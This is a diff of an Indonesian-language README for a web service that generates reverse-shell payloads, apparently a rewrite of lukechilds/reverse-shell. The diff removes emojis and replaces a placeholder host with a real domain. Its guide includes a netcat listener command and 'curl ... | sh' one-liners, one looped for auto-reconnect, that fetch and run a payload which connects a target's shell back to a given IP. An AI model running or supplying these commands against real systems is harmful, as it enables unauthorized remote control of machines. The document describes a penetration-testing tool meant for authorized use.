@@ -6,11 +6,11 @@ Rewrite of [lukechilds/reverse-shell](https://github.com/lukechilds/reverse-shel
 
 ## Fitur
 
-- ⚡ **Hono** — framework web ultra-cepat, satu codebase untuk semua runtime (Bun/Node/Deno/Cloudflare edge).
-- 🌐 **31 payload** dalam **14 bahasa/tool**: Bash (TCP/UDP/fd), Netcat (varian `-e`, `-c`, FIFO, SSL), Ncat, Socat (pty & SSL), Python 2/3 (TCP & PTY), PHP, Perl, Ruby, Node.js, PowerShell (TCP & UDP), Java, Lua, Go, OpenSSL, Awk, Telnet, CSH, Msfvenom.
-- 🤖 **Auto-detect** seperti service aslinya: `curl https://host/IP:PORT | sh` akan mendeteksi interpreter yang tersedia di target dan memilih payload yang cocok.
-- 📄 **Root ringan**: panduan 3 tahap dalam plain text, tanpa UI (nol bloat di bundel).
-- 🔌 **JSON API**: `/api/payloads?ip=1.2.3.4&port=1337&lang=python`.
+- **Hono** — framework web ultra-cepat, satu codebase untuk semua runtime (Bun/Node/Deno/Cloudflare edge).
+- **31 payload** dalam **14 bahasa/tool**: Bash (TCP/UDP/fd), Netcat (varian `-e`, `-c`, FIFO, SSL), Ncat, Socat (pty & SSL), Python 2/3 (TCP & PTY), PHP, Perl, Ruby, Node.js, PowerShell (TCP & UDP), Java, Lua, Go, OpenSSL, Awk, Telnet, CSH, Msfvenom.
+- **Auto-detect** seperti service aslinya: `curl https://host/IP:PORT | sh` akan mendeteksi interpreter yang tersedia di target dan memilih payload yang cocok.
+- **Root ringan**: panduan 3 tahap dalam plain text, tanpa UI (nol bloat di bundel).
+- **JSON API**: `/api/payloads?ip=1.2.3.4&port=1337&lang=python`.
 
 ## Panduan 3 Tahap
 
@@ -19,10 +19,10 @@ Rewrite of [lukechilds/reverse-shell](https://github.com/lukechilds/reverse-shel
 nc -l 1337
 
 # 2. Di target (authorized), eksekusi output service ini
-curl https://your-worker.workers.dev/10.10.10.10:1337 | sh
+curl https://revsh.jayy.my.id/10.10.10.10:1337 | sh
 
 # 3. Shell connect back. Auto-reconnect:
-while true; do curl https://your-worker.workers.dev/10.10.10.10:1337 | sh; sleep 5; done
+while true; do curl https://revsh.jayy.my.id/10.10.10.10:1337 | sh; sleep 5; done
 ```
 
 ## API
